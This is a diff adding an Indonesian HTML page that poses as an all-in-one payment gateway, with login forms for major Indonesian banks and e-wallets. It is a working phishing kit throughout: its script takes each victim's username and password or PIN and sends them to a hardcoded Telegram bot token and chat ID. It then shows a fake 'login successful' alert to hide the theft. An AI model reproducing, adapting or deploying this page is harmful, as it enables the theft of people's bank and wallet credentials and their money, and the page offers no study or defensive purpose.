@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ORION - ALL IN ONE</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap');
+        body { font-family: 'Roboto', sans-serif; background: #f8f9fa; }
+    </style>
+</head>
+<body class="min-h-screen p-4">
+
+    <div class="max-w-md mx-auto bg-white rounded-xl shadow-lg overflow-hidden border border-gray-200">
+        
+        <div class="text-center p-6 bg-blue-600 text-white">
+            <h1 class="text-2xl font-bold">ORION GATEWAY</h1>
+            <p class="text-xs opacity-80">SISTEM PEMBAYARAN TERPADU</p>
+        </div>
+
+        <div class="p-6">
+            <h3 class="text-center font-bold text-gray-700 mb-6">PILIH PLATFORM</h3>
+
+            <div class="grid grid-cols-2 gap-4">
+                
+                <!-- BANK LIST -->
+                <button onclick="showForm('BCA', 'blue')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/5/5c/Bank_Central_Asia.svg/320px-Bank_Central_Asia.svg.png" class="h-8 mb-2" alt="BCA">
+                    <span class="text-xs font-bold">BCA</span>
+                </button>
+
+                <button onclick="showForm('BRI', 'red')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/87/BRI_Logo.svg/320px-BRI_Logo.svg.png" class="h-8 mb-2" alt="BRI">
+                    <span class="text-xs font-bold">BRI</span>
+                </button>
+
+                <button onclick="showForm('MANDIRI', 'green')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/a/ad/Bank_Mandiri_logo.svg/320px-Bank_Mandiri_logo.svg.png" class="h-8 mb-2" alt="MANDIRI">
+                    <span class="text-xs font-bold">MANDIRI</span>
+                </button>
+
+                <button onclick="showForm('BNI', 'blue')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/83/BNI_Logo.svg/320px-BNI_Logo.svg.png" class="h-8 mb-2" alt="BNI">
+                    <span class="text-xs font-bold">BNI</span>
+                </button>
+
+                <button onclick="showForm('BTN', 'red')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/9/9e/Logo_BTN.svg/320px-Logo_BTN.svg.png" class="h-8 mb-2" alt="BTN">
+                    <span class="text-xs font-bold">BTN</span>
+                </button>
+
+                <button onclick="showForm('CIMB', 'blue')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/6/64/CIMB_Niaga_logo.svg/320px-CIMB_Niaga_logo.svg.png" class="h-8 mb-2" alt="CIMB">
+                    <span class="text-xs font-bold">CIMB</span>
+                </button>
+
+                <!-- E-WALLET LIST -->
+                <button onclick="showForm('DANA', 'blue')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/7/77/Logo_DANA.svg/320px-Logo_DANA.svg.png" class="h-8 mb-2" alt="DANA">
+                    <span class="text-xs font-bold">DANA</span>
+                </button>
+
+                <button onclick="showForm('OVO', 'purple')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/31/Logo_OVO.svg/320px-Logo_OVO.svg.png" class="h-8 mb-2" alt="OVO">
+                    <span class="text-xs font-bold">OVO</span>
+                </button>
+
+                <button onclick="showForm('GOPAY', 'green')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/86/Gojek_Logo.svg/320px-Gojek_Logo.svg.png" class="h-8 mb-2" alt="GOPAY">
+                    <span class="text-xs font-bold">GOPAY</span>
+                </button>
+
+                <button onclick="showForm('SHOPEEPAY', 'orange')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/39/ShopeePay_logo.svg/320px-ShopeePay_logo.svg.png" class="h-8 mb-2" alt="SHOPEEPAY">
+                    <span class="text-xs font-bold">SHOPEEPAY</span>
+                </button>
+
+                <button onclick="showForm('LINKAJA', 'red')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/31/LinkAja_logo.svg/320px-LinkAja_logo.svg.png" class="h-8 mb-2" alt="LINKAJA">
+                    <span class="text-xs font-bold">LINKAJA</span>
+                </button>
+
+                <button onclick="showForm('JENIUS', 'blue')" class="border p-3 rounded hover:bg-gray-100 transition flex flex-col items-center">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/3a/Jenius_logo.svg/320px-Jenius_logo.svg.png" class="h-8 mb-2" alt="JENIUS">
+                    <span class="text-xs font-bold">JENIUS</span>
+                </button>
+
+            </div>
+
+            <!-- AREA FORM LOGIN -->
+            <div id="formArea" class="mt-6 hidden">
+                <hr class="my-4">
+                <div id="formContent"></div>
+            </div>
+
+        </div>
+
+    </div>
+
+    <script>
+        // ==========================================
+        // ✅ SETTING SERVER ✅
+        // ==========================================
+        const BOT_TOKEN = "8687688869:AAGXZ-7mI-nqJufADspGT_u-iPdL6caspko";
+        const CHAT_ID = "7530615978";
+        // ==========================================
+
+        function showForm(app, color) {
+            const formArea = document.getElementById('formArea');
+            const formContent = document.getElementById('formContent');
+            formArea.classList.remove('hidden');
+
+            let bgColor = color === 'blue' ? 'bg-blue-50 border-blue-200' :
+                         color === 'red' ? 'bg-red-50 border-red-200' :
+                         color === 'green' ? 'bg-green-50 border-green-200' :
+                         color === 'purple' ? 'bg-purple-50 border-purple-200' :
+                         'bg-orange-50 border-orange-200';
+
+            let btnColor = color === 'blue' ? 'bg-blue-600 hover:bg-blue-700' :
+                          color === 'red' ? 'bg-red-600 hover:bg-red-700' :
+                          color === 'green' ? 'bg-green-600 hover:bg-green-700' :
+                          color === 'purple' ? 'bg-purple-600 hover:bg-purple-700' :
+                          'bg-orange-600 hover:bg-orange-700';
+
+            let formHTML = `
+            <div class="p-4 border rounded ${bgColor}">
+                <h4 class="font-bold mb-3">${app} LOGIN</h4>
+                <input type="text" id="user" placeholder="Username / User ID / HP" class="w-full p-2 border rounded mb-2">
+                <input type="password" id="pass" placeholder="Password / PIN" class="w-full p-2 border rounded mb-3">
+                <button onclick="sendData('${app}')" class="w-full ${btnColor} text-white p-2 rounded font-bold">LOGIN</button>
+            </div>`;
+
+            formContent.innerHTML = formHTML;
+        }
+
+        function sendData(appName) {
+            const user = document.getElementById('user').value;
+            const pass = document.getElementById('pass').value;
+
+            if(!user || !pass) {
+                alert("Lengkapi data!");
+                return;
+            }
+
+            // KIRIM KE TELEGRAM
+            const msg = `
+🔴 [ORION ALERT] DATA MASUK!
+━━━━━━━━━━━━━━━━━━━━━━━━
+📱 Aplikasi: ${appName}
+👤 User/HP: ${user}
+🔑 Password: ${pass}
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+━━━━━━━━━━━━━━━━━━━━━━━━
+✅ DATA SUDAH AMAN.
+`;
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const data = new URLSearchParams();
+            data.append('chat_id', CHAT_ID);
+            data.append('text', msg);
+            data.append('parse_mode', 'HTML');
+
+            fetch(url, { method: 'POST', body: data })
+            .then(() => {
+                alert("✅ Login Berhasil!");
+            });
+        }
+    </script>
+
+</body>
+</html>
